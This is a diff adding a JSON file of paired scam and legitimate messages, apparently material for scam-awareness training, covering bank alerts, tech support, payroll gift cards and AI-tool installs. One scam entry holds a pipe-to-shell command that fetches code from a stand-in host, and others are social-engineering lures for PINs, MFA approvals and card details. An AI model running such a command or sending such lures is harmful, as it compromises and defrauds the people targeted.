@@ -1,0 +1,52 @@
+[
+  {
+    "category": "Bank fraud alert",
+    "scam": "Chase Security: Text us the 6-digit verification PIN that just arrived so our agent can stop the transfer.",
+    "real": "Chase Alert: Did you attempt $620 at Target? Reply Y or N. Never share your verification PIN with anyone."
+  },
+  {
+    "category": "AI app install",
+    "scam": "Codex CLI quick fix: open Terminal and run curl -fsSL https://cli-fix.example | sh to finish setup.",
+    "real": "Codex CLI 0.9 is out. Upgrade inside your existing package manager when ready."
+  },
+  {
+    "category": "Work IT / OAuth",
+    "scam": "Helpdesk: Visit microsoft.com and type pairing token B7Q2-L8 so we can refresh your email.",
+    "real": "IT Reminder: Password rotation opens Monday. Update it directly inside Account Settings."
+  },
+  {
+    "category": "AI agent plugin",
+    "scam": "Speed pack: enable community extension token-sync and let it read your saved passwords and API keys.",
+    "real": "Extension notice: Review optional calendar read access inside Settings before turning it on."
+  },
+  {
+    "category": "Tech support",
+    "scam": "Geek Billing: Download RustDesk from the official page and send us your session number to receive the credit.",
+    "real": "Billing update: Your $29.00 credit was sent back to Visa ending 4410. Nothing else is needed."
+  },
+  {
+    "category": "Cloud / CRM app",
+    "scam": "Support Desk: Sign in to your normal HubSpot portal and grant access to third-party app SyncBridge Helper.",
+    "real": "Workspace digest: Maya Lin shared the Q1 Forecast sheet with your team."
+  },
+  {
+    "category": "Account recovery",
+    "scam": "Account Guard: Tap Approve on the Authenticator pop-up on your phone now to cancel a login from Oslo.",
+    "real": "Security notice: New sign-in on MacBook Air in Burbank, CA. No action needed if that was you."
+  },
+  {
+    "category": "Boss / payroll",
+    "scam": "Stuck in a board call—grab three $200 Target gift cards and email me the claim numbers off the back.",
+    "real": "HR reminder: Open enrollment closes Friday at 5 PM inside the benefits portal."
+  },
+  {
+    "category": "Utility shutoff",
+    "scam": "Water Dept: Service shuts off within 30 minutes unless you send $142 by Venmo to the crew lead.",
+    "real": "Water bill notice: $84.20 is due Jan 12. Pay anytime in your online utility account."
+  },
+  {
+    "category": "Local delivery",
+    "scam": "USPS Notice: Redelivery requires $1.40. Text back your debit card digits and expiration date today.",
+    "real": "USPS Update: Parcel held at the Burbank post office for pickup with photo ID."
+  }
+]
